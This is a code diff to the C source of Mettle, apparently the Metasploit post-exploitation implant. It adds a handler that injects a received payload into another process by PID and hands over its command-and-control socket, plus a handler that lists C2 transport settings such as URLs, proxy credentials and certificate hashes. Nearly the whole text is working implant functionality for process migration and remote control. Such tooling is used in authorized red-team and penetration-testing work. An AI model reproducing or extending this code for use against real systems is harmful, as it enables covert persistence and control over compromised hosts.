@@ -3,19 +3,96 @@
  * @brief Core API calls
  * @file tlv_coreapi.c
  */
-
 #include "crypttlv.h"
 #include "log.h"
 #include "tlv.h"
 #include "command_ids.h"
 #include "extensions.h"
 #include "util-common.h"
+#include "c2.h"
+#include "base_inject.h"
 
 #include <mettle.h>
 #include <errno.h>
 #include <stdlib.h>
 #include <unistd.h>
 #include <fcntl.h>
+#include <limits.h>
+
+
+#ifdef METTLE_CAN_MIGRATE
+struct migrate_context {
+	struct mettle *m;
+	int release_fd;
+};
+
+static void migrate_break_cb(struct c2 *c2, void *arg)
+{
+	struct migrate_context *migration = arg;
+	if (migrate_release(migration->release_fd) == 0)
+		ev_break(mettle_get_loop(migration->m), EVBREAK_ALL);
+	else
+		log_error("migration child did not accept the transport: %s", strerror(errno));
+	free(migration);
+}
+
+static struct tlv_packet *core_migrate(struct tlv_handler_ctx *ctx)
+{
+	uint32_t pid, arch, technique;
+	size_t payload_len = 0, stub_len = 0;
+	struct mettle *m = ctx->arg;
+	struct c2 *c2 = mettle_get_c2(m);
+	struct tlv_dispatcher *td = ctx->td;
+
+	if (tlv_packet_get_u32(ctx->req, TLV_TYPE_MIGRATE_PID, &pid) < 0 ||
+		pid == 0 || pid > INT_MAX ||
+		tlv_packet_get_u32(ctx->req, TLV_TYPE_MIGRATE_ARCH, &arch) < 0 ||
+		arch != METTLE_MIGRATE_ARCH ||
+		tlv_packet_get_u32(ctx->req, TLV_TYPE_MIGRATE_TECHNIQUE, &technique) < 0 ||
+		technique != METTLE_MIGRATE_TECHNIQUE)
+		return tlv_packet_response_result(ctx, TLV_RESULT_FAILURE);
+
+	const void *payload = tlv_packet_get_raw(ctx->req,
+		TLV_TYPE_MIGRATE_PAYLOAD, &payload_len);
+	const void *stub = tlv_packet_get_raw(ctx->req,
+		TLV_TYPE_MIGRATE_STUB, &stub_len);
+	if (!payload || !payload_len)
+		return tlv_packet_response_result(ctx, TLV_RESULT_FAILURE);
+	if (!stub || !stub_len)
+		return tlv_packet_response_result(ctx, TLV_RESULT_FAILURE);
+
+	struct tlv_packet *response = tlv_packet_response_result(ctx, TLV_RESULT_SUCCESS);
+	if (!response)
+		return NULL;
+	struct migrate_context *migration = calloc(1, sizeof(*migration));
+	if (!migration) {
+		tlv_packet_free(response);
+		return tlv_packet_response_result(ctx, TLV_RESULT_FAILURE);
+	}
+	migration->m = m;
+	migration->release_fd = -1;
+	int fd = c2_transport_get_socket_fd(c2_get_current_transport(c2));
+	if (!migrate((pid_t)pid, arch, stub, stub_len, payload, payload_len, fd,
+		&migration->release_fd)) {
+		log_error("migration into process %u failed: %s", pid, strerror(errno));
+		free(migration);
+		tlv_packet_free(response);
+		return tlv_packet_response_result(ctx, TLV_RESULT_FAILURE);
+	}
+
+	/* Queue the response before arming the drain callback: TCP may send it
+	 * synchronously, while HTTP completes it in a later request callback. */
+	if (tlv_dispatcher_enqueue_response(td, response) < 0) {
+		close(migration->release_fd);
+		free(migration);
+		tlv_packet_free(response);
+		return tlv_packet_response_result(ctx, TLV_RESULT_FAILURE);
+	}
+	tlv_handler_ctx_free(ctx);
+	c2_when_egress_drained(c2, migrate_break_cb, migration);
+	return NULL;
+}
+#endif
 
 static void add_command_id(uint32_t command_id, void *arg)
 {
@@ -219,6 +296,85 @@ done:
 	return p;
 }
 
+static struct tlv_packet *add_optional_str(struct tlv_packet *p,
+	uint32_t type, const char *value)
+{
+	return value ? tlv_packet_add_str(p, type, value) : p;
+}
+
+static struct tlv_packet *add_verb_config(struct tlv_packet *p,
+	uint32_t type, const struct c2_verb_config *vc)
+{
+	if (!p || !vc)
+		return p;
+	struct tlv_packet *v = tlv_packet_new(type, 0);
+	for (int i = 0; i < vc->uri_count; i++)
+		v = add_optional_str(v, TLV_TYPE_C2_URI, vc->uris[i]);
+	v = tlv_packet_add_u32(v, TLV_TYPE_C2_ENC_INBOUND, vc->enc_inbound);
+	v = tlv_packet_add_u32(v, TLV_TYPE_C2_ENC_OUTBOUND, vc->enc_outbound);
+	v = tlv_packet_add_u32(v, TLV_TYPE_C2_ENC_UUID, vc->enc_uuid);
+	v = tlv_packet_add_u32(v, TLV_TYPE_C2_PREFIX_SKIP, vc->prefix_skip);
+	v = tlv_packet_add_u32(v, TLV_TYPE_C2_SUFFIX_SKIP, vc->suffix_skip);
+	if (vc->prefix)
+		v = tlv_packet_add_raw(v, TLV_TYPE_C2_PREFIX, vc->prefix, vc->prefix_len);
+	if (vc->suffix)
+		v = tlv_packet_add_raw(v, TLV_TYPE_C2_SUFFIX, vc->suffix, vc->suffix_len);
+	v = add_optional_str(v, TLV_TYPE_C2_UUID_PREFIX, vc->uuid_prefix);
+	v = add_optional_str(v, TLV_TYPE_C2_UUID_SUFFIX, vc->uuid_suffix);
+	v = add_optional_str(v, TLV_TYPE_C2_UUID_GET, vc->uuid_get);
+	v = add_optional_str(v, TLV_TYPE_C2_UUID_HEADER, vc->uuid_header);
+	v = add_optional_str(v, TLV_TYPE_C2_UUID_COOKIE, vc->uuid_cookie);
+	if (!v) {
+		tlv_packet_free(p);
+		return NULL;
+	}
+	return tlv_packet_add_child(p, v);
+}
+
+static struct tlv_packet *core_transport_list(struct tlv_handler_ctx *ctx)
+{
+	struct mettle *m = ctx->arg;
+	struct c2 *c2 = mettle_get_c2(m);
+	struct c2_transport *first = c2_get_current_transport(c2);
+	struct c2_transport *t = first;
+	struct tlv_packet *p = tlv_packet_response_result(ctx, TLV_RESULT_SUCCESS);
+	/* Session expiry is not enforced by Mettle yet. */
+	p = tlv_packet_add_u32(p, TLV_TYPE_SESSION_EXPIRY, 0);
+#ifdef METTLE_CAN_MIGRATE
+	p = tlv_packet_add_u32(p, TLV_TYPE_MIGRATE_TECHNIQUE, METTLE_MIGRATE_TECHNIQUE);
+#endif
+	while (t && p) {
+		const struct c2_transport_config empty = {0};
+		struct c2_transport_config *tc = c2_transport_get_config(t);
+		const struct c2_transport_config *config = tc ? tc : &empty;
+		struct tlv_packet *group = tlv_packet_new(TLV_TYPE_C2, 0);
+		group = tlv_packet_add_str(group, TLV_TYPE_C2_URL, c2_transport_uri(t));
+		group = tlv_packet_add_u32(group, TLV_TYPE_C2_COMM_TIMEOUT, config->comm_timeout);
+		group = tlv_packet_add_u32(group, TLV_TYPE_C2_RETRY_TOTAL, config->retry_total);
+		group = tlv_packet_add_u32(group, TLV_TYPE_C2_RETRY_WAIT, config->retry_wait);
+		group = add_optional_str(group, TLV_TYPE_C2_UA, c2_transport_ua(t));
+		group = add_optional_str(group, TLV_TYPE_C2_PROXY_URL, config->proxy_url);
+		group = add_optional_str(group, TLV_TYPE_C2_PROXY_USER, config->proxy_user);
+		group = add_optional_str(group, TLV_TYPE_C2_PROXY_PASS, config->proxy_pass);
+		group = add_optional_str(group, TLV_TYPE_C2_HEADERS, config->custom_headers);
+		group = add_optional_str(group, TLV_TYPE_C2_UUID, config->c2_uuid);
+		if (config->cert_hash)
+			group = tlv_packet_add_raw(group, TLV_TYPE_C2_CERT_HASH,
+				config->cert_hash, config->cert_hash_len);
+		group = add_verb_config(group, TLV_TYPE_C2_GET, config->c2_get);
+		group = add_verb_config(group, TLV_TYPE_C2_POST, config->c2_post);
+		if (!group) {
+			tlv_packet_free(p);
+			return NULL;
+		}
+		p = tlv_packet_add_child(p, group);
+		t = c2_get_next_transport(t);
+		if (t == first)
+			break;
+	}
+	return p;
+}
+
 void tlv_register_coreapi(struct mettle *m)
 {
 	struct tlv_dispatcher *td = mettle_get_tlv_dispatcher(m);
@@ -226,9 +382,13 @@ void tlv_register_coreapi(struct mettle *m)
 	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_ENUMEXTCMD, core_enumextcmd, m);
 	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_MACHINE_ID, core_machine_id, m);
 	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_SET_UUID, core_set_uuid, m);
+#ifdef METTLE_CAN_MIGRATE
+	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_MIGRATE, core_migrate, m);
+#endif
 	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_GET_SESSION_GUID, core_get_session_guid, m);
 	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_SET_SESSION_GUID, core_set_session_guid, m);
 	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_NEGOTIATE_TLV_ENCRYPTION, core_negotiate_tlv_encryption, m);
 	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_LOADLIB, core_loadlib, m);
 	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_SHUTDOWN, core_shutdown, m);
+	tlv_dispatcher_add_handler(td, COMMAND_ID_CORE_TRANSPORT_LIST, core_transport_list, m);
 }
